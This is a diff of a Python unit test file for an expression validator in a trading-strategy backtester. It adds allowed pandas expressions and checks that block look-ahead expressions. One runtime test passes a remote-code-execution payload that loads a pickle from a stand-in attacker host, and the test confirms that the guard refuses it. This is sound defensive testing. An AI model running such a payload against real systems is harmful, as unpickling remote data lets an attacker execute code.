@@ -4,10 +4,9 @@ from app.strategies.expression_guard import ExpressionValidationError, validate_
 
 
 class ExpressionGuardAcceptsRealStrategiesTests(unittest.TestCase):
-    """Every expression the LLM prompt and rule-engine fallback can emit must still run."""
+    """Every expression that the reader or a language model writes must still run."""
 
     VALID = [
-        # straight from nlp_backtester.SYSTEM_PROMPT's documented patterns
         "(df['day_return'].shift(1) >= 1.0) & (df['day_return'].shift(2) >= 1.0)",
         "(df['RSI_14'] > 30) & (df['RSI_14'].shift(1) <= 30)",
         "df['week_return'] < -5.0",
@@ -22,7 +21,10 @@ class ExpressionGuardAcceptsRealStrategiesTests(unittest.TestCase):
         "df['close'] > df['close'].rolling(20).mean()",
         "~(df['close'] < df['EMA_20'])",
         "(df['close'] < df['EMA_20']) | (df['RSI_14'] > 70)",
-        # the ask_ai_service recovery-idea default
+        # settings by their names, and a line of the tester's own prompt
+        "df['close'] > df['close'].ewm(span=100, adjust=False).mean()",
+        "df['close'] >= df['high'].rolling(252, min_periods=60).max() * 0.95",
+        "df['close'] > df['high'].expanding().max().shift(1)",
         "(df['week_return'].shift(1) < -5.0) & (df['day_return'] > 5.0) & (df['RSI_14'] > 30)",
     ]
 
@@ -84,6 +86,12 @@ class ExpressionGuardBlocksAttacksTests(unittest.TestCase):
         with self.assertRaises(ExpressionValidationError):
             validate_expression("df['not_a_real_column'] > 1")
 
+    def test_blocks_a_look_at_a_later_day(self):
+        for expr in ["df['close'].shift(-1) > 1", "df['close'].pct_change(periods=-5) > 0", "df['close'] < df['close'].mean()", "df['close'] == df['high'].max()"]:
+            with self.subTest(expr=expr):
+                with self.assertRaises(ExpressionValidationError):
+                    validate_expression(expr)
+
     def test_blocks_oversized_and_empty(self):
         with self.assertRaises(ExpressionValidationError):
             validate_expression("")
@@ -94,7 +102,7 @@ class ExpressionGuardBlocksAttacksTests(unittest.TestCase):
 
 
 class ExpressionGuardRuntimeTests(unittest.TestCase):
-    """_eval_safe must reject a hostile expression before evaluating it."""
+    """The tester must reject a hostile expression before evaluating it."""
 
     def _frame(self):
         import pandas as pd
@@ -108,20 +116,19 @@ class ExpressionGuardRuntimeTests(unittest.TestCase):
             "volume": [1_000_000] * 60,
         })
 
-    def test_eval_safe_runs_a_valid_expression(self):
-        from app.strategies.nlp_backtester import _eval_safe, _prepare_df
+    def test_a_valid_expression_runs(self):
+        from app.strategies.rule_columns import with_columns
+        from app.strategies.rule_test import days_when
 
-        frame = _prepare_df(self._frame())
-        result = _eval_safe("df['close'] > df['SMA_20']", frame)
+        result = days_when("df['close'] > df['SMA_20']", with_columns(self._frame(), {"SMA_20"}))
         self.assertEqual(result.dtype, bool)
         self.assertTrue(result.any())
 
-    def test_eval_safe_refuses_rce_payload(self):
-        from app.strategies.nlp_backtester import _eval_safe, _prepare_df
+    def test_a_hostile_one_is_refused(self):
+        from app.strategies.rule_test import days_when
 
-        frame = _prepare_df(self._frame())
         with self.assertRaises(ExpressionValidationError):
-            _eval_safe("pd.read_pickle('https://attacker.example/x.pkl')", frame)
+            days_when("pd.read_pickle('https://attacker.example/x.pkl')", self._frame())
 
 
 if __name__ == "__main__":
